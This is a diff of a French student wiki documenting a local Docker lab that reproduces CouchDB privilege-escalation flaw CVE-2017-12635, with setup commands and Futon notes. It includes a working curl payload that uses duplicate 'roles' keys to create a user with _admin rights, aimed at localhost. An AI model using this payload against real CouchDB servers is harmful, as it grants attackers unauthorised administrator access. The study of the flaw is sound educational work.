@@ -1,5 +1,4 @@
-Welcome to the Etude_Faille_CVE_12636 wiki!
-# Etude_Faille_CVE_12635 & 12636
+# ****Welcome to the Etude_Faille_CVE_12635_12636 wiki!****
 Travail réalisé dans le cadre du certificat SEOC 2020/2021
 - julien.roussely@sfr.fr 
 - couliou.yannick@gmail.com 
@@ -13,26 +12,35 @@ Travail réalisé dans le cadre du certificat SEOC 2020/2021
 
 ### Téléchargement du depot GITHUB sur votre machine virtuelle
    https://github.com/Guillaumeclavel/Etude_Faille_CVE_12636  
+![Telechargement](./images/Capture1_telechargement.PNG)
     /!\ Dépot Public : pas de droit accès à gérer 
 
 ## Extraction et positionnement dans le répertoire de travail 
    Extraction de l'archive dans le repertoire Home
- 
-## ETAPE 1 : Création du docker contenenat le serveur "couchdb"
-### Lancement du docker-compose ou 
-docker
+![Extract](./images/Capture2_Extract.PNG) 
+## 1) Lancement du docker serveur "couchdb"
+### Via le docker-compose 
+Avec la ligne de commande de suivante`docker-compose up`
+
+![DockerCompose](./images/Capture3_Docker_compose_lancement.PNG)
+ ### En ligne de commande
 `docker container run -d --name couchdb-sandbox -p 5984:5984 couchdb:1.6.1`
 
-### Vérification de la création du serveur:
+## 2) Vérification de la création du serveur:
+### En ligne de commande via CURL
 `curl -X GET http://localhost:5984`
-
+Tuto Curl disponible ici -> https://curl.se/docs/httpscripting.html  
+### Ou via l'interface "Futon"
+Futon permet d’exploiter toutes les fonctionnalités de CouchDB et rend aisée l’utilisation des fonctionnalités avancées.
+À l’aide de Futon, nous pouvons créer et détruire des bases de données, consulter et éditer des documents, créer et parcourir les vues MapReduce et déclencher la réplication entre les bases de données.
+Pour accéder à Futon depuis votre navigateur web, allez sur :
+`http://127.0.0.1:5984/_utils/`
+![Futon](./images/Capture4_Couch_DB_Verification_BonFonctionnement.PNG)
 ## ETAPE 2 : Mise en en évidence de la faille 12635
 ### Vérification des base de données créée:
 `curl -X GET http://localhost:5984/_all_dbs`
-
 ### Création d'une nouvelle base:
 `curl -X PUT http://localhost:5984/records`
-
 ### Création du compte admin: 
 `curl -X PUT http://localhost:5984/_config/admins/admin -d '"admin"'`  
 
@@ -46,9 +54,9 @@ Pas bon car par le bon compte utilisateur.
 Fonctionnelle car utilisation du compte admin.
 
 ### Création d'un doc nouvel utilisateur admin avec la faille:
-`curl -X PUT http://localhost:5984/_users/org.couchdb.user:guest \
-    -H "Accept: application/json" \
-    -H "Content-Type: application/json" \
+`curl -X PUT http://localhost:5984/_users/org.couchdb.user:guest \  
+    -H "Accept: application/json" \  
+    -H "Content-Type: application/json" \  
     -d '{"name": "guest", "password": "guest", "roles": ["_admin"], "roles": [], "type": "user"}'`  
 
 ### Suppression du répertoire créer précédement:
